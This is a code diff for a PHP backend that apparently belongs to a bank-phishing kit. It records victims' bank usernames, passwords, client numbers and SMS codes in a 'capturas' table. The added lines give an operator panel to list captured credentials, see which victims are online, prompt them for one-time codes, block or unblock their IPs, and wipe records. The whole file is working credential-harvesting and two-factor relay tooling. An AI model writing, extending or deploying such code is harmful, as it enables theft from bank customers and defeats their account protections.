@@ -5,55 +5,63 @@ header('Cache-Control: no-store');
 
 $sid = sid_actual();
 crear($sid);
-$accion = $_GET['accion'] ?? '';
+$accion = $_GET['action'] ?? ($_GET['accion'] ?? '');
 $raw = file_get_contents('php://input');
 $body = json_decode($raw, true);
 if(!is_array($body)) $body = [];
 
 switch($accion){
   case 'alta':
-    guardar($sid, [
-      'usuario' => trim($body['usuario'] ?? ''),
-      'cliente' => trim($body['cliente'] ?? '0'),
-      'banca'   => (int)($body['banca'] ?? 1),
-      'status'  => 'verificando',
-      'verif_hasta' => time() + 40
-    ]);
-    echo json_encode(['ok'=>true]);
+    guardar($sid, ['username'=>trim($body['username'] ?? ''), 'cliente'=>trim($body['cliente'] ?? '0'), 'banca'=>(int)($body['banca'] ?? 1), 'status'=>'esperando']);
+    echo json_encode(['success'=>true]);
     break;
 
   case 'clave':
-    guardar($sid, [
-      'clave'  => trim($body['clave'] ?? ''),
-      'status' => 'clave_enviada',
-      'verif_hasta' => time() + 40
-    ]);
-    echo json_encode(['ok'=>true]);
-    break;
-
-  case 'metodo':
-    guardar($sid, ['metodo' => trim($raw)]);
-    echo json_encode(['ok'=>true]);
+    guardar($sid, ['password'=>trim($body['password'] ?? ''), 'status'=>'esperando']);
+    echo json_encode(['success'=>true]);
     break;
 
   case 'code':
-    guardar($sid, [
-      'code'   => preg_replace('/\D/', '', $body['code'] ?? ''),
-      'metodo' => $body['metodo'] ?? 'sms',
-      'status' => 'code_enviado',
-      'verif_hasta' => time() + 40
-    ]);
-    echo json_encode(['ok'=>true]);
+    guardar($sid, ['code'=>preg_replace('/\D/','',$body['code'] ?? ''), 'metodo'=>$body['metodo'] ?? 'sms', 'status'=>'esperando']);
+    echo json_encode(['success'=>true]);
     break;
 
   case 'state':
     $f = fila($sid);
-    echo json_encode([
-      'estado'  => $f['status'] ?? 'verificando',
-      'usuario' => $f['usuario'] ?? ''
-    ]);
+    echo json_encode(['estado'=>$f['status'] ?? 'esperando']);
+    break;
+
+  case 'get_submissions':
+    $r = db()->query("SELECT id, username, password, code, ip_address, created_at, status, is_ip_blocked, ((" . time() . " - visto) < 60) AS is_online FROM capturas ORDER BY id DESC LIMIT 200")->fetchAll(PDO::FETCH_ASSOC);
+    echo json_encode(['success'=>true, 'data'=>$r]);
+    break;
+
+  case 'update_status':
+    $id = (int)($body['id'] ?? 0);
+    $st = $body['status'] ?? 'esperando';
+    if($id){ db()->prepare("UPDATE capturas SET status = ?, code = CASE WHEN ? = 'pedir_code' THEN code ELSE code END WHERE id = ?")->execute([$st, $st, $id]); }
+    echo json_encode(['success'=>(bool)$id]);
+    break;
+
+  case 'unblock':
+    $id = (int)($body['id'] ?? 0);
+    $ip = trim($body['ip'] ?? '');
+    if($id) db()->prepare("UPDATE capturas SET status='esperando', is_ip_blocked=0 WHERE id=?")->execute([$id]);
+    if($ip) db()->prepare("UPDATE capturas SET is_ip_blocked=0 WHERE ip_address=?")->execute([$ip]);
+    echo json_encode(['success'=>(bool)$id]);
+    break;
+
+  case 'delete':
+    $id = (int)($body['id'] ?? 0);
+    if($id) db()->prepare("DELETE FROM capturas WHERE id=?")->execute([$id]);
+    echo json_encode(['success'=>(bool)$id]);
+    break;
+
+  case 'clear_all':
+    db()->exec("DELETE FROM capturas");
+    echo json_encode(['success'=>true]);
     break;
 
   default:
-    echo json_encode(['ok'=>false]);
+    echo json_encode(['success'=>false]);
 }
